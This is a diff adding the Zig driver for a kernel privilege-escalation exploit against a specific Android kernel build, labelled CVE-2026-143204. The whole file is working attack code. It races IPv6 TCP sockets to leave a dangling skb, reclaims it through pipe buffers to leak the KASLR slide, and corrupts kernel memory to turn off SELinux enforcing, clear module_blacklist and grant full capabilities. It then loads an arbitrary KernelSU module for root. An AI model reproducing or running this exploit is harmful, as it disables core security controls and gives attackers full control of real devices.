@@ -1,0 +1,263 @@
+//! o3pe — CVE-2026-143204 privilege escalation path (project o3-143204-pe).
+//!
+//! Single executable, single process chain (no external phase binaries):
+//!   1. arm tracefs kprobes, fork -> child credential pointer (pcr probe)
+//!   2. leak stage(s): IPv6 TCP role-switch race -> dangling skb ->
+//!      pipe_buffer reclaim -> anon_pipe_buf_ops -> KASLR slide
+//!   3. enforce phase: final stage(s) with __sock_wfree on selinux_state
+//!   4. mb phase (only if cmdline carries module_blacklist=)
+//!   5. cap phase: final stage(s) with sock_rfree on cred->cap_effective
+//!   6. load an arbitrary compatible LKM from /data/local/tmp/ksu.ko
+//!
+//! Failure semantics: once any attempt has morphed a listener (or the leak
+//! gate passed), the process owns descriptors that reference freed kernel
+//! objects.  It must NEVER exit or close them; it quarantines (pause
+//! forever) instead.  Retries are only allowed before such state exists.
+
+const std = @import("std");
+const s = @import("xr_sys.zig");
+const sys = @import("sys.zig");
+const log = @import("log.zig");
+const net = @import("xr_net.zig");
+const race = @import("xr_race.zig");
+const leak = @import("xr_leak.zig");
+const root = @import("xr_root.zig");
+const ksu = @import("ksu.zig");
+
+// Tuned for the target kernel on device (raw-syscall cntvct clock):
+// base morph delay 20 us, 95 BPF_DIV instructions, zigzag sweep step 2 us.
+const LEAK_DELAY: u32 = 20;
+const EXP_DELAY: u32 = 20;
+const X_DIVS: u32 = 95;
+const SWEEP_STEP: u32 = 2;
+
+const KSU_KO: [*:0]const u8 = "/data/local/tmp/ksu.ko";
+const KSUFD_KO: [*:0]const u8 = "/data/local/tmp/ksufd.ko";
+
+const Stop = enum { full, leak, enforce, cap };
+
+/// Optional single argument: stop after a phase for bring-up / debugging.
+/// No argument runs the full chain.
+fn parseStop() Stop {
+    var buf: [512]u8 = undefined;
+    const text = sys.readFile("/proc/self/cmdline", &buf) catch return .full;
+    const first_z = std.mem.indexOfScalar(u8, text, 0) orelse return .full;
+    const start = first_z + 1;
+    if (start >= text.len) return .full;
+    const end = std.mem.indexOfScalarPos(u8, text, start, 0) orelse text.len;
+    const arg = text[start..end];
+    if (arg.len == 0) return .full;
+    if (std.mem.eql(u8, arg, "leak")) return .leak;
+    if (std.mem.eql(u8, arg, "enforce")) return .enforce;
+    if (std.mem.eql(u8, arg, "cap")) return .cap;
+    if (std.mem.eql(u8, arg, "help") or std.mem.eql(u8, arg, "-h") or std.mem.eql(u8, arg, "--help")) {
+        log.print("usage: o3pe [leak|enforce|cap]\n", .{});
+        sys.exit(0);
+    }
+    log.eprint("usage: o3pe [leak|enforce|cap]\n", .{});
+    sys.exit(2);
+}
+
+/// Quarantine: keep the process (and all its hazardous fds) alive forever.
+/// Must never be replaced by exit while dangling kernel objects exist.
+fn quarantine(success: bool, msg: []const u8) noreturn {
+    log.print("QUARANTINE success={d} reason={s}\n", .{ @intFromBool(success), msg });
+    _ = sys.writeFile("/proc/self/oom_score_adj", "-1000") catch {};
+    root.stopTrace();
+    while (true) sys.usleep(1_000_000);
+}
+
+const Phase = struct {
+    mode: root.Mode,
+    bias: u32,
+    mb_target: u64,
+};
+
+/// Per-stage morph delay when a sweep step is requested: zigzag around the
+/// tuned base (base, +s, -s, +2s, -2s, ...) so a boot whose CPU frequency /
+/// filter duration shifts the optimum in either direction still lands in the
+/// window within the stage budget.
+fn stageDelay(base: u32, step: u32, stage: u32) u32 {
+    if (step == 0 or stage == 0) return base;
+    const mag = ((stage + 1) / 2) * step;
+    if ((stage & 1) == 1) return base + mag;
+    return if (base > mag) base - mag else 1;
+}
+
+fn runPhase(ph: Phase, cpus: [4]u32, filter: []const net.SockFilter, slide: u64, cred: u64) bool {
+    const b = ph.bias;
+    // Warm-up: arm + drain the guard sockets once, never shoots.
+    // Reference CPU rotation for warmup is cpu_ring[1],[2],[3],[0].
+    switch (root.runStage(ph.mode, 0, b, EXP_DELAY, filter, cpus[1], cpus[2], cpus[3], cpus[0], slide, cred, ph.mb_target, true)) {
+        .fatal => quarantine(false, "warmup stage fatal"),
+        else => {},
+    }
+    root.clearTrace();
+
+    var fstage: u32 = 0;
+    while (fstage < 8) : (fstage += 1) {
+        const r = fstage + 2;
+        const sdelay = stageDelay(EXP_DELAY, SWEEP_STEP, fstage);
+        log.print("[*] phase={s} final stage {d} delay={d}\n", .{ @tagName(ph.mode), fstage, sdelay });
+        switch (root.runStage(ph.mode, fstage, b, sdelay, filter, cpus[r & 3], cpus[(r + 1) & 3], cpus[(r + 2) & 3], cpus[(r + 3) & 3], slide, cred, ph.mb_target, false)) {
+            .ok => {
+                root.stopTrace();
+                return true;
+            },
+            .miss => continue,
+            .fatal => quarantine(false, "final stage fatal"),
+        }
+    }
+    return false;
+}
+
+pub fn main() void {
+    s.ignoreFatalSignals();
+    s.deadline_ms = s.nowMs() + 280_000;
+    s.initFastClock();
+    // Persist the shell-created log directory entry before any hazard exists.
+    sys.fsyncPath("/data/local/tmp");
+    const stop = parseStop();
+
+    // Raise RLIMIT_NOFILE to the hard limit (guard sockets + uhid spray).
+    if (s.getRlimit(s.RLIMIT_NOFILE)) |lim| {
+        var raised = lim;
+        raised.cur = lim.max;
+        s.setRlimit(s.RLIMIT_NOFILE, raised) catch {};
+    } else |_| {}
+
+    var cpus: [4]u32 = undefined;
+    var n_cpu: u32 = 0;
+    const mask = s.getAffinity() catch {
+        log.eprint("[-] sched_getaffinity failed\n", .{});
+        sys.exit(1);
+    };
+    var b: u32 = 0;
+    while (b < 64 and n_cpu < 4) : (b += 1) {
+        if ((mask & (@as(u64, 1) << @intCast(b))) != 0) {
+            cpus[n_cpu] = b;
+            n_cpu += 1;
+        }
+    }
+    if (n_cpu < 4) {
+        log.eprint("[-] need 4 CPUs, have {d}\n", .{n_cpu});
+        sys.exit(1);
+    }
+
+    // Only the gc3c layout is covered by this port.
+    const uts = sys.uname();
+    const rel = sys.releaseStr(&uts);
+    if (std.mem.indexOf(u8, rel, "gc3cd730ba182") == null) {
+        log.eprint("KPROF_UNSUPPORTED release={s}\n", .{rel});
+        sys.exit(1);
+    }
+    log.print("[i] kernel {s}\n", .{rel});
+
+    root.setupTrace() catch |err| {
+        log.eprint("[-] trace setup failed err={s}\n", .{@errorName(err)});
+        sys.exit(1);
+    };
+    const cred = root.ownCredSetup() catch |err| {
+        log.eprint("[-] own cred setup failed err={s}\n", .{@errorName(err)});
+        sys.exit(1);
+    };
+    log.print("[i] cred={x} cpus={d},{d},{d},{d}\n", .{ cred, cpus[0], cpus[1], cpus[2], cpus[3] });
+
+    // The leak stages do not read trace at all (only final stages do, and
+    // each re-arms it after clearTrace): stop the irq event flood for the
+    // whole leak phase.
+    root.stopTrace();
+    const filter = net.buildHotFilter(X_DIVS) catch {
+        log.eprint("[-] filter build failed\n", .{});
+        sys.exit(1);
+    };
+
+    var slide: u64 = 0;
+    var got = false;
+    var stage: u32 = 0;
+    while (stage < 8 and !got) : (stage += 1) {
+        const r = stage % 4;
+        const ldelay = stageDelay(LEAK_DELAY, SWEEP_STEP, stage);
+        log.print("[*] leak stage {d} delay={d}\n", .{ stage, ldelay });
+        switch (leak.runLeakStage(stage, ldelay, filter, cpus[r], cpus[(r + 1) % 4], cpus[(r + 2) % 4], cpus[(r + 3) % 4], &slide)) {
+            .ok => got = true,
+            .miss => {},
+            .fatal => quarantine(false, "leak stage fatal"),
+        }
+    }
+    if (!got) {
+        log.eprint("[-] P2_LEAK_FAIL\n", .{});
+        if (race.hazard_retained) quarantine(false, "leak exhausted");
+        sys.exit(1);
+    }
+    log.print("[+] P2_SLIDE slide={x}\n", .{slide});
+    if (stop == .leak) quarantine(true, "stop_after_leak");
+
+    // ---- phase 1: clear SELinux enforcing --------------------------------
+    if (root.readEnforce() catch true) {
+        log.print("[*] phase enforce\n", .{});
+        if (!runPhase(.{ .mode = .enforce, .bias = 0, .mb_target = 0 }, cpus, filter, slide, cred)) {
+            quarantine(false, "enforce stages exhausted");
+        }
+        log.print("[+] ENFORCE_HIT\n", .{});
+        if (stop == .enforce) quarantine(true, "stop_after_enforce");
+    } else {
+        log.print("[i] enforce already 0\n", .{});
+    }
+
+    // ---- phase 2: clear module_blacklist if present ----------------------
+    const mb_ptr = root.readModuleBlacklistPtr() catch |err| {
+        log.eprint("[-] mb pointer probe failed err={s}\n", .{@errorName(err)});
+        quarantine(false, "mb probe failed");
+    };
+    if (mb_ptr) |ptr| {
+        log.print("[*] phase module_blacklist ptr={x}\n", .{ptr});
+        if (!runPhase(.{ .mode = .mb, .bias = 512, .mb_target = ptr }, cpus, filter, slide, cred)) {
+            quarantine(false, "mb stages exhausted");
+        }
+        log.print("[+] MB_CLEARED\n", .{});
+    } else {
+        log.print("[i] module_blacklist not set\n", .{});
+    }
+
+    // ---- phase 3: cap_effective + LKM load --------------------------------
+    log.print("[*] phase cap\n", .{});
+    if (!runPhase(.{ .mode = .cap, .bias = 1024, .mb_target = 0 }, cpus, filter, slide, cred)) {
+        quarantine(false, "cap stages exhausted");
+    }
+    log.print("[+] CAPEFF_FULL uid={d}\n", .{ s.getuid() });
+    if (stop == .cap) quarantine(true, "stop_after_cap");
+
+    // Install /data/local/tmp/ksu.ko: any official or derivative LKM built
+    // for a compatible kernel works, because symbols are resolved by name
+    // against the target kernel's full kallsyms map (see ksu.zig).
+    var ksu_ok = false;
+    var ksu_live = ksu.moduleLive();
+    if (ksu.loadFile(KSU_KO, slide, "allow_shell=1")) |st| {
+        log.print("[+] KSU_INPROC_FINIT ok bound={d} missing={d} size={d}\n", .{ st.bound, st.missing, st.size });
+        ksu_ok = true;
+        ksu_live = true;
+    } else |err| {
+        log.print("[*] KSU_INPROC_FINIT err={s} kernelsu_live={}\n", .{ @errorName(err), ksu_live });
+        if (err == error.AlreadyExists) {
+            ksu_ok = true;
+            ksu_live = true;
+        }
+    }
+    if (ksu_ok) {
+        // kernelsu is live (loaded now or already present): best-effort
+        // helper module; its absence/error does not affect `su`.
+        if (ksu.loadFile(KSUFD_KO, slide, "")) |st| {
+            log.print("[+] KSUFD_FINIT ok bound={d} missing={d} size={d}\n", .{ st.bound, st.missing, st.size });
+        } else |err| {
+            log.print("[*] KSUFD_FINIT err={s}\n", .{@errorName(err)});
+        }
+    }
+
+    // Hold every descriptor forever either way: the cap_eff stage has
+    // already left hazardous kernel state behind.
+    ksu_live = ksu.moduleLive();
+    const capeff = root.capEff() orelse 0;
+    log.print("[+] ROOT_PROOF uid={d} capeff={x} kernelsu_live={}\n", .{ s.getuid(), capeff, ksu_live });
+    quarantine(ksu_ok or ksu_live, "root");
+}
